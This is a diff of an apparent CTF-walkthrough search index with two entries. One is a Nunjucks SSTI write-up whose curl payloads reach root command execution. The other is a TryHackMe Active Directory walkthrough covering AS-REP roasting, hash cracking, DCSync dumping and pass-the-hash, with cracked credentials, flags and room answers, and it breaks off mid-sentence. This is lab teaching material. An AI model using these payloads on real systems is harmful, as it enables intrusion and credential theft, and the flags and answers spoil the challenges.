@@ -3818,6 +3818,246 @@
     "searchBody": "🧬 Templates SSTI Walkthrough 🧬 Platform: Pentest Garage | Category: Web Security | Difficulty: Hard Date Completed: 29 September 2026 --- 🎯 Objective > Exploit a Server-Side Template Injection SSTI vulnerability in a custom 404 error handler to break out of the template sandbox, achieve Remote Code Execution RCE on Node.js, and capture the flag. Figure 0: Challenge overview and target details. 🛠️ Tools Used | Tool | Purpose | | :--- | :--- | | Nmap | Port scanning and service version discovery. | | Feroxbuster | High-speed directory brute-forcing. | | cURL | Interacting with HTTP endpoints and transmitting payload strings. | | Node.js / Nunjucks | Sandbox breakout research and payload construction. | --- 🔍 1. Reconnaissance & Enumeration 🌐 Network Scanning We begin by fingerprinting the exposed web services on the target host: nmap -Pn -sV -sC -p 80,443 ctf-amar2244-templates-3024b073.challenges.pentestgarage.com Figure 1: Nmap reveals Nginx reverse proxy on ports 80/443 and Express response signatures. 📂 Web & Directory Enumeration Next, we probe the landing page: export TARGET=\"http://ctf-amar2244-templates-3024b073.challenges.pentestgarage.com\" curl -i \"$TARGET/\" Figure 2: The landing page returns minimal static HTML with no interactive forms. To identify hidden endpoints, we run feroxbuster : feroxbuster -u \"$TARGET/\" -t 20 -n -q Figure 3: Feroxbuster identifies /users and /stylesheets/style.css. Requesting /users returns a generic respond with a resource message, providing no attack surface. --- 🚪 2. Vulnerability Discovery: Server-Side Template Injection SSTI ⚠️ Testing Custom Error Handlers When requesting a non-existent route, the custom 404 handler reflects the request path: curl -i \"$TARGET/test\" Figure 4: The custom 404 page reflects the requested path: &lt;h1&gt;Page \"/test\" Not Found!&lt;/h1&gt;. 🧪 Confirming Template Evaluation To verify if the reflected string is evaluated by a server-side template engine, we inject a basic arithmetic expression {{7 7}} . We use curl's -g flag to prevent globbing: curl -g \"$TARGET/\\{\\{7\\ 7\\}\\}\" Figure 5: The server evaluates the expression and returns /49, confirming SSTI! The response renders /49 instead of literal {{7 7}} , conclusively confirming Server-Side Template Injection SSTI . --- ⚡ 3. Exploitation: Sandbox Escape & Remote Code Execution 🧩 Identifying the Template Engine The server runs Node.js / Express and uses the {{ ... }} syntax, characteristic of Nunjucks . In Nunjucks, built-in global objects such as range expose access to JavaScript constructors. By traversing range.constructor , we gain access to the Function constructor and can execute arbitrary JavaScript within the Node.js process runtime. curl -g \"$TARGET/\\{\\{range.constructor\\ \\\"return\\ process.version\\ \\\"\\ \\ \\ \\}\\}\" Output: v20.3.1 Confirms arbitrary JS execution in Node.js . 💻 Executing Operating System Commands Through process.mainModule.require , we can load Node's native child_process module and invoke execSync : curl -g \"$TARGET/\\{\\{range.constructor\\ \\\"return\\ process.mainModule.require\\ \\'child_process\\'\\ .execSync\\ \\'id\\'\\ .toString\\ \\ \\ \\\"\\ \\ \\ \\}\\}\" Figure 6: RCE output confirms execution as the root user uid=0 . Output: uid=0 root gid=0 root groups=0 root --- 🚩 4. Filesystem Enumeration & Flag Retrieval Using $IFS Internal Field Separator to replace space characters and avoid URL malformation, we enumerate the filesystem: curl -g \"$TARGET/\\{\\{range.constructor\\ \\\"return\\ process.mainModule.require\\ \\'child_process\\'\\ .execSync\\ \\'pwd\\;ls\\$IFS-la\\$IFS/\\;ls\\$IFS-la\\$IFS/app\\'\\ .toString\\ \\ \\ \\\"\\ \\ \\ \\}\\}\" The root directory contains a readable /flag.txt . We extract it using cat : curl -g \"$TARGET/\\{\\{range.constructor\\ \\\"return\\ process.mainModule.require\\ \\'child_process\\'\\ .execSync\\ \\'cat\\$IFS/flag.txt\\'\\ .toString\\ \\ \\ \\\"\\ \\ \\ \\}\\}\" Figure 7: Successfully extracting the challenge flag. --- 🏁 5. Flag ctf{re8ooHeTiS9fush0peemeifig3aicaem} --- 🛡️ 6. Root Cause & Defensive Recommendations Click to expand vulnerability details & remediation guide 📌 Root Cause Analysis The flaw arises from passing user-supplied input directly to the template compiler: // VULNERABLE CODE PATTERN const nunjucks = require 'nunjucks' ; app.use req, res => { // Unsafely compiles dynamic strings with user input: const rendered = nunjucks.renderString Page \"${req.path}\" Not Found! ; res.status 404 .send rendered ; } ; Because renderString treats the entire string as executable template code, untrusted user inputs containing template syntax {{ ... }} are parsed and executed by the engine. --- 🔒 Remediation Strategies 1. Pass User Input as Template Data, Never Template Code: Render pre-compiled, static template files and pass the dynamic path as an escaped data variable: // SECURE CODE PATTERN res.status 404 .render '404.html', { path: req.path } ; In 404.html : Page \"{{ path }}\" Not Found! Nunjucks automatically HTML-escapes data variables and never evaluates them as code expressions. 2. Run Applications with Least Privilege: The Node.js server ran as root uid=0 , allowing an application-level vulnerability to immediately yield complete host compromise. Always run production Node apps under an unprivileged user e.g., node or www-data . 3. Deploy Web Application Firewalls WAF : Monitor and filter suspicious expressions {{ , }} , constructor , execSync in request paths and query parameters. --- 🧠 7. Key Learnings & Takeaways - Error Handlers as Attack Surface: Custom error pages and 404 handlers frequently reflect client input and must adhere to the same strict validation standards as business endpoints. - Node.js Sandbox Escape Mechanics: In JavaScript template engines like Nunjucks, access to built-in object prototypes and constructors range.constructor often provides an unobstructed path to process.mainModule.require and full RCE. - Space Sanitization Bypasses: Using shell variables like $IFS bypasses HTTP URL space parsing constraints without corrupting the payload. --- Walkthrough updated on 29 September 2026."
   },
   {
+    "slug": "attacktivedirectory",
+    "title": "Attacktive Directory — Machine Walkthrough",
+    "platform": "TryHackMe",
+    "category": "Machine Exploitation",
+    "difficulty": "Medium",
+    "targetOS": "Linux",
+    "targetIP": null,
+    "date": "25 November 2026",
+    "flagsCaptured": "Completed",
+    "summary": "Conduct an end-to-end penetration test and security audit against an insecure Windows Active Directory Domain Controller (`spookysec.local`). The assessment requires enumerating exposed network and directory services via Nmap, performing Kerberos pre-authentication username discovery using Kerbrute, executing an AS-REP Roasting attack against service account `svc-admin` using Impacket's `GetNPUsers.py`, cracking the Kerberos 5 AS-REP hash with John the Ripper to obtain plaintext credentials (`management2005`), performing authenticated SMB share enumeration to recover a base64-encoded backup administrator credential (`backup:backup2517860`), abusing Active Directory replication privileges via DRSUAPI with Impacket's `secretsdump.py` to dump `NTDS.DIT` password hashes, and executing a Pass-the-Hash attack using Evil-WinRM to achieve full Domain Admin command execution and exfiltrate all user and root flags.",
+    "githubFileUrl": "https://github.com/root-amar/tryhackme-walkthroughs/blob/main/attacktivedirectory/README.md",
+    "repoName": "tryhackme-walkthroughs",
+    "headings": [
+      {
+        "level": 2,
+        "title": "Target & Mission Objective",
+        "id": "target-mission-objective"
+      },
+      {
+        "level": 2,
+        "title": "️ Tools & Technologies Used",
+        "id": "tools-technologies-used"
+      },
+      {
+        "level": 2,
+        "title": "Flag Capture Matrix (3 / 3 Flags Solved)",
+        "id": "flag-capture-matrix-3-3-flags-solved"
+      },
+      {
+        "level": 2,
+        "title": "️ MITRE ATT&CK® Enterprise Mapping",
+        "id": "mitre-att-ck-enterprise-mapping"
+      },
+      {
+        "level": 2,
+        "title": "Phase 1: Port Scanning & Active Directory Reconnaissance",
+        "id": "phase-1-port-scanning-active-directory-reconnaissance"
+      },
+      {
+        "level": 3,
+        "title": "1. Full TCP Port Sweep",
+        "id": "1-full-tcp-port-sweep"
+      },
+      {
+        "level": 3,
+        "title": "2. Service Versioning & Domain Fingerprinting",
+        "id": "2-service-versioning-domain-fingerprinting"
+      },
+      {
+        "level": 2,
+        "title": "Phase 2: Kerberos Username Enumeration (Kerbrute)",
+        "id": "phase-2-kerberos-username-enumeration-kerbrute"
+      },
+      {
+        "level": 3,
+        "title": "1. Tooling & Wordlist Setup",
+        "id": "1-tooling-wordlist-setup"
+      },
+      {
+        "level": 3,
+        "title": "2. Executing Kerbrute `userenum`",
+        "id": "2-executing-kerbrute-userenum"
+      },
+      {
+        "level": 2,
+        "title": "Phase 3: AS-REP Roasting & Password Cracking (Flag 1)",
+        "id": "phase-3-as-rep-roasting-password-cracking-flag-1"
+      },
+      {
+        "level": 3,
+        "title": "1. Harvesting Kerberos AS-REP Hashes",
+        "id": "1-harvesting-kerberos-as-rep-hashes"
+      },
+      {
+        "level": 3,
+        "title": "2. Offline Password Cracking with John the Ripper",
+        "id": "2-offline-password-cracking-with-john-the-ripper"
+      },
+      {
+        "level": 2,
+        "title": "Phase 4: Authenticated SMB Enumeration & Credential Harvesting",
+        "id": "phase-4-authenticated-smb-enumeration-credential-harvesting"
+      },
+      {
+        "level": 3,
+        "title": "1. Mapping Domain SMB Shares",
+        "id": "1-mapping-domain-smb-shares"
+      },
+      {
+        "level": 3,
+        "title": "2. Accessing the `backup` Share",
+        "id": "2-accessing-the-backup-share"
+      },
+      {
+        "level": 3,
+        "title": "3. Exfiltrating & Decoding Backup Credentials",
+        "id": "3-exfiltrating-decoding-backup-credentials"
+      },
+      {
+        "level": 2,
+        "title": "Phase 5: Domain Privilege Escalation via DCSync / DRSUAPI",
+        "id": "phase-5-domain-privilege-escalation-via-dcsync-drsuapi"
+      },
+      {
+        "level": 3,
+        "title": "1. Vulnerability Analysis: Active Directory Directory Replication Rights",
+        "id": "1-vulnerability-analysis-active-directory-directory-replication-rights"
+      },
+      {
+        "level": 3,
+        "title": "2. Dumping `NTDS.DIT` with Impacket `secretsdump.py`",
+        "id": "2-dumping-ntds-dit-with-impacket-secretsdump-py"
+      },
+      {
+        "level": 2,
+        "title": "Phase 6: Pass-the-Hash & Flag Recovery",
+        "id": "phase-6-pass-the-hash-flag-recovery"
+      },
+      {
+        "level": 3,
+        "title": "1. Authenticating as Domain Administrator via Evil-WinRM",
+        "id": "1-authenticating-as-domain-administrator-via-evil-winrm"
+      },
+      {
+        "level": 3,
+        "title": "2. Capturing Domain Administrator Root Flag",
+        "id": "2-capturing-domain-administrator-root-flag"
+      },
+      {
+        "level": 3,
+        "title": "3. Capturing Backup Account PrivEsc Flag",
+        "id": "3-capturing-backup-account-privesc-flag"
+      },
+      {
+        "level": 3,
+        "title": "4. Capturing `svc-admin` User Flag",
+        "id": "4-capturing-svc-admin-user-flag"
+      },
+      {
+        "level": 2,
+        "title": "TryHackMe Room Question & Answer Summary",
+        "id": "tryhackme-room-question-answer-summary"
+      },
+      {
+        "level": 3,
+        "title": "Task 3: Welcome to Attacktive Directory & Enumeration",
+        "id": "task-3-welcome-to-attacktive-directory-enumeration"
+      },
+      {
+        "level": 3,
+        "title": "Task 4: Enumerating Users via Kerberos",
+        "id": "task-4-enumerating-users-via-kerberos"
+      },
+      {
+        "level": 3,
+        "title": "Task 5: Abusing Kerberos (ASREPRoasting)",
+        "id": "task-5-abusing-kerberos-asreproasting"
+      },
+      {
+        "level": 3,
+        "title": "Task 6: Back to the Basics (SMB Enumeration)",
+        "id": "task-6-back-to-the-basics-smb-enumeration"
+      },
+      {
+        "level": 3,
+        "title": "Task 7: Elevating Privileges within the Domain",
+        "id": "task-7-elevating-privileges-within-the-domain"
+      },
+      {
+        "level": 3,
+        "title": "Task 8: Flag Submission Panel",
+        "id": "task-8-flag-submission-panel"
+      },
+      {
+        "level": 2,
+        "title": "️ Enterprise Defensive Hardening & Remediation Blueprint",
+        "id": "enterprise-defensive-hardening-remediation-blueprint"
+      },
+      {
+        "level": 3,
+        "title": "1. Root Cause Analysis",
+        "id": "1-root-cause-analysis"
+      },
+      {
+        "level": 3,
+        "title": "2. Actionable Hardening Recommendations",
+        "id": "2-actionable-hardening-recommendations"
+      }
+    ],
+    "mitreAttack": [
+      {
+        "tactic": "Reconnaissance",
+        "techniqueId": "T1595.002",
+        "techniqueName": "Active Scanning: Vulnerability Scanning"
+      },
+      {
+        "tactic": "Discovery",
+        "techniqueId": "T1087.002",
+        "techniqueName": "Account Discovery: Domain Account"
+      },
+      {
+        "tactic": "Credential Access",
+        "techniqueId": "T1558.004",
+        "techniqueName": "Steal or Forge Kerberos Tickets: AS-REP Roasting"
+      },
+      {
+        "tactic": "Credential Access",
+        "techniqueId": "T1110.002",
+        "techniqueName": "Brute Force: Password Cracking"
+      },
+      {
+        "tactic": "Lateral Movement",
+        "techniqueId": "T1021.002",
+        "techniqueName": "Remote Services: SMB/Windows Admin Shares"
+      },
+      {
+        "tactic": "Collection",
+        "techniqueId": "T1005",
+        "techniqueName": "Data from Local System"
+      },
+      {
+        "tactic": "Credential Access",
+        "techniqueId": "T1003.006",
+        "techniqueName": "OS Credential Dumping: DCSync"
+      },
+      {
+        "tactic": "Defense Evasion / Lateral Movement",
+        "techniqueId": "T1550.002",
+        "techniqueName": "Use Alternate Authentication Material: Pass the Hash"
+      },
+      {
+        "tactic": "Execution",
+        "techniqueId": "T1059.001",
+        "techniqueName": "Command and Scripting Interpreter: PowerShell"
+      }
+    ],
+    "cvss": null,
+    "searchBody": "⬅️ Back to TryHackMe Tracker | 🏠 Portfolio Root 🏰 Attacktive Directory — Machine Walkthrough 🏰 Platform: TryHackMe | Room: Attacktive Directory | Difficulty: Medium | Target OS: Windows Server 2019 Active Directory Domain: spookysec.local | NetBIOS: THM-AD | DC Hostname: AttacktiveDirectory.spookysec.local Date Completed: 25 November 2026 ! Platform - TryHackMe https://img.shields.io/badge/Platform-TryHackMe-red?style=flat-square&logo=tryhackme https://tryhackme.com/ ! Room - Attacktive Directory https://img.shields.io/badge/Room-Attacktive%20Directory-blueviolet?style=flat-square&logo=windows https://tryhackme.com/room/attacktivedirectory ! Difficulty - Medium https://img.shields.io/badge/Difficulty-Medium-orange?style=flat-square ./README.md ! Status - Solved https://img.shields.io/badge/Status-100%25%20Completed%20 3%20Flags -success?style=flat-square&logo=checkmarx ./README.md ! MITRE ATT&CK https://img.shields.io/badge/MITRE%20ATT%26CK-T1595%20%7C%20T1087%20%7C%20T1558.004%20%7C%20T1003.006%20%7C%20T1550.002-red?style=flat-square https://attack.mitre.org/ ! CVSS v3.1 https://img.shields.io/badge/Max%20Severity-9.8%20 Critical -critical?style=flat-square https://nvd.nist.gov/vuln-metrics/cvss/v3-calculator --- 🎯 Target & Mission Objective > Conduct an end-to-end penetration test and security audit against an insecure Windows Active Directory Domain Controller spookysec.local . The assessment requires enumerating exposed network and directory services via Nmap, performing Kerberos pre-authentication username discovery using Kerbrute, executing an AS-REP Roasting attack against service account svc-admin using Impacket's GetNPUsers.py , cracking the Kerberos 5 AS-REP hash with John the Ripper to obtain plaintext credentials management2005 , performing authenticated SMB share enumeration to recover a base64-encoded backup administrator credential backup:backup2517860 , abusing Active Directory replication privileges via DRSUAPI with Impacket's secretsdump.py to dump NTDS.DIT password hashes, and executing a Pass-the-Hash attack using Evil-WinRM to achieve full Domain Admin command execution and exfiltrate all user and root flags. - Target System: Windows Server 2019 Build 10.0.17763 , Domain: spookysec.local , Domain Controller: AttacktiveDirectory.spookysec.local THM-AD . - Attacker Workstation: Kali Linux AMAR.P on TryHackMe . - Primary Tooling: Nmap , Kerbrute , Impacket GetNPUsers.py , secretsdump.py , John the Ripper , smbclient , Evil-WinRM , base64 . Figure 1: TryHackMe Attacktive Directory Room Overview & Activity Tracking. --- 🛠️ Tools & Technologies Used | Tool | Purpose in Assessment | | :--- | :--- | | Nmap | Comprehensive port scanning, Active Directory service fingerprinting, and NetBIOS name resolution. | | Kerbrute | Rapid Kerberos pre-authentication username enumeration userenum against the Domain Controller KDC. | | Impacket GetNPUsers.py | Harvesting Kerberos 5 AS-REP ticket hashes for accounts with Kerberos pre-authentication disabled DONT_REQ_PREAUTH . | | John the Ripper | High-performance offline dictionary cracking of AS-REP hashes krb5asrep using rockyou.txt . | | smbclient | Interactive SMB share listing -L and authenticated backup directory extraction. | | Impacket secretsdump.py | Performing DCSync attacks via Microsoft DRSUAPI RPC calls to extract all domain password hashes from NTDS.DIT . | | Evil-WinRM | PowerShell remote management client executing Pass-the-Hash -H authentication to obtain interactive administrative shells. | --- 🏁 Flag Capture Matrix 3 / 3 Flags Solved | Flag Target | Account Name | Target Artifact Path | Captured Flag Value | | :---: | :--- | :--- | :--- | | User Flag | svc-admin | C:\\Users\\svc-admin\\desktop\\user.txt.txt | TryHackMe{K3rb3r0s_Pr3_4uth} | | PrivEsc Flag | backup | C:\\Users\\backup\\desktop\\PrivEsc.txt | TryHackMe{B4ckM3UpSc0tty!} | | Domain Admin Flag | Administrator | C:\\Users\\Administrator\\desktop\\root.txt | TryHackMe{4ctiveD1rectoryM4st3r} | --- 🗺️ MITRE ATT&CK® Enterprise Mapping | Tactic | Technique ID | Technique Name | Description in Challenge | | :--- | :--- | :--- | :--- | | Reconnaissance | T1595.002 | Active Scanning: Vulnerability Scanning | Full-port TCP port discovery identifying Kerberos, LDAP, SMB, and WinRM endpoints. | | Discovery | T1087.002 | Account Discovery: Domain Account | Brute-forcing valid Active Directory user accounts using Kerbrute. | | Credential Access | T1558.004 | Steal or Forge Kerberos Tickets: AS-REP Roasting | Requesting encrypted TGTs for accounts without Kerberos pre-authentication requirement. | | Credential Access | T1110.002 | Brute Force: Password Cracking | Offline dictionary cracking of AS-REP hashes using John the Ripper and rockyou.txt . | | Lateral Movement | T1021.002 | Remote Services: SMB/Windows Admin Shares | Authenticating to SMB over port 445/tcp to access the backup network share. | | Collection | T1005 | Data from Local System | Recovering base64-encoded credentials from backup_credentials.txt . | | Credential Access | T1003.006 | OS Credential Dumping: DCSync | Leveraging Domain Controller replication rights DRSUAPI to dump NTDS.DIT . | | Defense Evasion / Lateral Movement | T1550.002 | Use Alternate Authentication Material: Pass the Hash | Authenticating as Domain Administrator over WinRM using NTLM password hash -H . | | Execution | T1059.001 | Command and Scripting Interpreter: PowerShell | Interactive remote PowerShell administration through Evil-WinRM. | --- 🔍 Phase 1: Port Scanning & Active Directory Reconnaissance 1. Full TCP Port Sweep An initial comprehensive Nmap scan was executed targeting all 65,535 TCP ports: nmap -sV -sC -p- -vv 10.48.168.36 Figure 2: Initial Nmap TCP port sweep revealing full Active Directory domain controller services. 2. Service Versioning & Domain Fingerprinting A targeted script and version probe revealed the detailed domain architecture: nmap -Pn -sV -sC 10.48.168.36 Figure 3: Nmap Service Detection — Identification of spookysec.local and NetBIOS domain THM-AD. PORT STATE SERVICE VERSION 53/tcp open domain Simple DNS Plus 80/tcp open http Microsoft IIS httpd 10.0 88/tcp open kerberos-sec Microsoft Windows Kerberos server time: 2026-11-23 08:27:12Z 135/tcp open msrpc Microsoft Windows RPC 139/tcp open netbios-ssn Microsoft Windows netbios-ssn 389/tcp open ldap Microsoft Windows Active Directory LDAP Domain: spookysec.local 445/tcp open microsoft-ds? 464/tcp open kpasswd5? 593/tcp open ncacn_http Microsoft Windows RPC over HTTP 1.0 636/tcp open tcpwrapped 3268/tcp open ldap Microsoft Windows Active Directory LDAP Domain: spookysec.local 3269/tcp open tcpwrapped 3389/tcp open ms-wbt-server Microsoft Terminal Services | ssl-cert: Subject: commonName=AttacktiveDirectory.spookysec.local | rdp-ntlm-info: | Target_Name: THM-AD | NetBIOS_Domain_Name: THM-AD | NetBIOS_Computer_Name: ATTACKTIVEDIREC | DNS_Domain_Name: spookysec.local | DNS_Computer_Name: AttacktiveDirectory.spookysec.local | Product_Version: 10.0.17763 5985/tcp open http Microsoft HTTPAPI httpd 2.0 SSDP/UPnP |_http-title: Not Found 🔎 Key Reconnaissance Takeaways - Active Directory Domain: spookysec.local Invalid TLD: .local - NetBIOS Domain Name: THM-AD - NetBIOS Computer Name: ATTACKTIVEDIREC - Domain Controller FQDN: AttacktiveDirectory.spookysec.local - Operating System: Windows Server 2019 Build 10.0.17763 - Authentication Services: Kerberos 88/tcp , LDAP/GC 389/3268/tcp , SMB 445/tcp , WinRM 5985/tcp . --- 👥 Phase 2: Kerberos Username Enumeration Kerbrute 1. Tooling & Wordlist Setup Because Kerberos port 88 is exposed, we can perform fast username pre-authentication enumeration using Kerbrute . Unlike SMB, Kerberos user enumeration does not trigger Windows account lockout policies when checking for valid user principals. Download and install Kerbrute wget https://github.com/ropnop/kerbrute/releases/download/v1.0.3/kerbrute_linux_amd64 chmod +x kerbrute_linux_amd64 sudo mv kerbrute_linux_amd64 /usr/local/bin/kerbrute Download room userlist curl https://raw.githubusercontent.com/Sq00ky/attacktive-directory-tools/master/userlist.txt > userc.txt Figure 4: Kerbrute Setup and userlist download. 2. Executing Kerbrute userenum Running kerbrute userenum against the Domain Controller: kerbrute userenum -d spookysec.local --dc 10.48.168.36 userc.txt Figure 5: Kerbrute Enumeration — Discovery of 8 unique domain usernames. The scan successfully isolated 8 unique valid domain user accounts: - james - svc-admin Notable service account - robin - darkstar - administrator - backup Notable backup account - paradox - ori These usernames were saved to validusers.txt for subsequent credential attacks: Figure 6: Valid Domain Accounts Compiled into validusers.txt. --- 🎯 Phase 3: AS-REP Roasting & Password Cracking Flag 1 1. Harvesting Kerberos AS-REP Hashes With a list of valid domain usernames, we query the Kerberos Key Distribution Center KDC using Impacket's GetNPUsers.py to identify accounts configured with the UF_DONT_REQUIRE_PREAUTH attribute User does not require Kerberos pre-authentication : /usr/share/doc/python3-impacket/examples/GetNPUsers.py spookysec.local/ -dc-ip 10.48.168.36 -usersfile validusers.txt -request Figure 7: AS-REP Roasting — Successfully extracting TGT hash for svc-admin. The service account svc-admin does not require pre-authentication, immediately disclosing its Kerberos AS-REP ticket hash: $krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:e6ae402d7384a99bb9d278b9fbcaf846$c4127127d02599443ba4a54b689d4093f33e253c110e740eb299ebae198fb3ad4fe21fe5cd15c217e510f6f75d021aac53439d0410bbee3c91f2d7beeb6e24cf4027fecf8b9fcbfb32d557d18895ad40bbf4e300c141cd00469a2c56ed07c7eb68835488354b95434fca22806ed120702abac19eb445cb51b9ee01d57dae2f0aaaa35110ec7a1855209b1212daa58cafa67dfe86ea4cb8319341581baf8136b4b5f5338bf7cf46b5741749e7076a5934c2d9f51f1c021adcf25155349af5ddae9e470ede20627d93d4e21151ca05c7cfcbbd10cec44acb4827e124eec9275896ad6596bcdf1ffbc1a0801cbf0eef06d15aa4e The hash was saved into attacktive-hash.txt : Figure 8: Raw Kerberos 5 AS-REP etype 23 Hash saved to disk. 2. Offline Password Cracking with John the Ripper The hash was submitted to John the Ripper using the rockyou.txt dictionary: john --wordlist=/usr/share/wordlists/rockyou.txt attacktive-hash.txt Figure 9: John the Ripper Cracking AS-REP Hash — management2005 recovered in 3 seconds. Loaded 1 password hash krb5asrep, Kerberos 5 AS-REP etype 17/18/23 management2005 $krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL 1g 0:00:00:03 DONE 0.3184g/s 1859Kp/s - Hashcat Format / Mode: Kerberos 5 AS-REP etype 23 Hashcat mode 18200 - Cracked Credentials: svc-admin:management2005 Note: The user flag for svc-admin is retrieved in Phase 5 via WinRM: TryHackMe{K3rb3r0s_Pr3_4uth} --- 📂 Phase 4: Authenticated SMB Enumeration & Credential Harvesting 1. Mapping Domain SMB Shares Using our compromised credentials svc-admin:management2005 , we connect to the SMB service to list all shared folders: smbclient -L //10.48.168.36 -U 'svc-admin' -m SMB3 -W SPOOKYSEC.LOCAL Figure 10: Authenticated SMB Share Listing — Discovery of non-standard backup share. The server returned 6 shares: - ADMIN$ Remote Admin - backup Custom Backup share! - C$ Default drive share - IPC$ Remote IPC - NETLOGON Logon server share - SYSVOL Logon server share 2. Accessing the backup Share Connecting interactively to the backup share: smbclient //10.48.168.36/backup -U 'svc-admin' Figure 11: backup Share Contents — Discovery of backup_credentials.txt. smb: \\> ls . D 0 Sat Apr 4 15:08:39 2020 .. D 0 Sat Apr 4 15:08:39 2020 backup_credentials.txt A 48 Sat Apr 4 15:08:53 2020 3. Exfiltrating & Decoding Backup Credentials Downloading backup_credentials.txt to the attacker workstation and inspecting its contents: cat backup_credentials.txt echo \"YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw\" | base64 -d Figure 12: Base64 Decoded Credentials for backup@spookysec.local. YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw --> backup@spookysec.local:backup2517860 - Harvested Domain Credentials: backup:backup2517860 Note: The privesc flag for backup is retrieved in Phase 5 via WinRM: TryHackMe{B4ckM3UpSc0tty!} --- ⚡ Phase 5: Domain Privilege Escalation via DCSync / DRSUAPI 1. Vulnerability Analysis: Active Directory Directory Replication Rights The domain account backup is a member of the Backup Operators or delegated with directory synchronization privileges: - Replicating Directory Changes - Replicating Directory Changes All Figure 13: Active Directory Directory Synchronization Permissions for the backup account. These rights permit the account to masquerade as another Domain Controller and request directory synchronization updates via the Directory Replication Service DRS Remote Protocol DRSUAPI , effectively allowing full dumping of all password hashes in NTDS.DIT without running code on the Domain Controller. 2. Dumping NTDS.DIT with Impacket secretsdump.py Executing secretsdump.py targeting the Domain Controller using backup 's credentials: /usr/share/doc/python3-impacket/examples/secretsdump.py spookysec.local/backup:backup2517860@10.48.168.36 Figure 14: DRSUAPI NTDS.DIT Dump — Extracting all domain user password hashes. Figure 15: secretsdump.py Output — Recovering Administrator NTLM hash and Kerberos keys. Dumping Domain Credentials domain\\uid:rid:lmhash:nthash Using the DRSUAPI method to get NTDS.DIT secrets Administrator:500:aad3b435b51404eeaad3b435b51404ee:0e0363213e37b94221497260b0bcb4fc::: Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0::: krbtgt:502:aad3b435b51404eeaad3b435b51404ee:0e2ed8158c27bed09861033026be4c21::: spookysec.local\\svc-admin:1114:aad3b435b51404eeaad3b435b51404ee:fc0f1e5359e372aa1f69147375ba6809::: spookysec.local\\backup:1118:aad3b435b51404eeaad3b435b51404ee:19741bde08e135f4b40f1ca9aab45538::: - Domain Administrator NTLM Hash: 0e0363213e37b94221497260b0bcb4fc --- 🚩 Phase 6: Pass-the-Hash & Flag Recovery 1. Authenticating as Domain Administrator via Evil-WinRM Because port 5985/tcp WinRM is open, we can authenticate directly with the Administrator's NTLM hash using Evil-WinRM with the -H option Pass-the-Hash : Note: Machine was rebooted on 2026-11-25 to IP 10.48.133.124 evil-winrm -i 10.48.133.124 -u 'Administrator' -H '0e0363213e37b94221497260b0bcb4fc' Figure 16: Evil-WinRM Session — Authenticated as thm-ad\\administrator. Evil-WinRM PS C:\\Users\\Administrator\\Documents> whoami thm-ad\\administrator 2. Capturing Domain Administrator Root Flag Navigating to the Administrator's Desktop: Evil-WinRM PS C:\\Users\\Administrator\\Documents> cd .. Evil-WinRM PS C:\\Users\\Administrator> cd desktop Evil-WinRM PS C:\\Users\\Administrator\\desktop> ls Directory: C:\\Users\\Administrator\\desktop Mode LastWriteTime Length Name ---- ------------- ------ ---- -a---- 4/4/2020 11:39 AM 32 root.txt Evil-WinRM PS C:\\Users\\Administrator\\desktop> cat root.txt TryHackMe{4ctiveD1rectoryM4st3r} Figure 17: Administrator Root Flag Captured. > 🎯 Captured Administrator Flag: TryHackMe{4ctiveD1rectoryM4st3r} 3. Capturing Backup Account PrivEsc Flag Navigating to the backup user desktop: Evil-WinRM PS C:\\Users\\Administrator\\desktop> cd C:\\Users\\backup\\desktop Evil-WinRM PS C:\\Users\\backup\\desktop> ls Directory: C:\\Users\\backup\\desktop Mode LastWriteTime Length Name ---- ------------- ------ ---- -a---- 4/4/2020 12:19 PM 26 PrivEsc.txt Evil-WinRM PS C:\\Users\\backup\\desktop> cat PrivEsc.txt TryHackMe{B4ckM3UpSc0tty!} Figure 18: Backup User PrivEsc Flag Captured. > 🎯 Captured Backup Flag: TryHackMe{B4ckM3UpSc0tty!} 4. Capturing svc-admin User Flag Navigating to the svc-admin user desktop: Evil-WinRM PS C:\\Users\\backup\\desktop> cd C:\\Users\\svc-admin\\desktop Evil-WinRM PS C:\\Users\\svc-admin\\desktop> ls Directory: C:\\Users\\svc-admin\\desktop Mode LastWriteTime Length Name ---- ------------- ------ ---- -a---- 4/4/2020 12:18 PM 28 user.txt.txt Evil-WinRM PS C:\\Users\\svc-admin\\desktop> cat user.txt.txt TryHackMe{K3rb3r0s_Pr3_4uth} Figure 19: svc-admin User Flag Captured. > 🎯 Captured User Flag: TryHackMe{K3rb3r0s_Pr3_4uth} --- 📝 TryHackMe Room Question & Answer Summary Task 3: Welcome to Attacktive Directory & Enumeration Figure 20: Task 3 Submitted Answers. | Question | Answer | | :--- | :--- | | What tool will allow us to enumerate port 139/445? | enum4linux | | What is the NetBIOS-Domain Name of the machine? | THM-AD | | What invalid TLD do people commonly use for their Active Directory Domain? | .local | Task 4: Enumerating Users via Kerberos Figure 21: Task 4 Submitted Answers. | Question | Answer | | :--- | :--- | | What command within Kerbrute will allow us to enumerate valid usernames? | userenum | | What notable account is discovered? These should jump out at you | svc-admin | | What is the other notable account is discovered? These should jump out at you | backup | Task 5: Abusing Kerberos ASREPRoasting Figure 22: Task 5 Submitted Answers. | Question | Answer | | :--- | :--- | | Which user account can you query a ticket from with no password? | svc-admin | | Looking at the Hashcat Examples Wiki page, what type of Kerberos hash did we retrieve from the KDC? | Kerberos 5 AS-REP etype 23 | | What mode is the hash? | 18200 | | Now crack the hash with the modified password list provided, what is the user accounts password? | management2005 | Task 6: Back to the Basics SMB Enumeration Figure 23: Task 6 Submitted Answers. | Question | Answer | | :--- | :--- | | What utility can we use to map remote SMB shares? | smbclient | | Which option will list shares? | -L | | How many remote shares is the server listing? | 6 | | There is one particular share that we have access to that contains a text file. Which share is it? | backup | | What is the content of the file? | YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw | | Decoding the contents of the file, what is the full contents? | backup@spookysec.local:backup2517860 | Task 7: Elevating Privileges within the Domain Figure 24: Task 7 Submitted Answers. | Question | Answer | | :--- | :--- | | What method allowed us to dump NTDS.DIT? | DRSUAPI | | What is the Administrators NTLM hash? | 0e0363213e37b94221497260b0bcb4fc | | What method of attack could allow us to authenticate as the user without the password? | Pass The Hash | | Using a tool called Evil-WinRM what option will allow us to use a hash? | -H | Task 8: Flag Submission Panel Figure 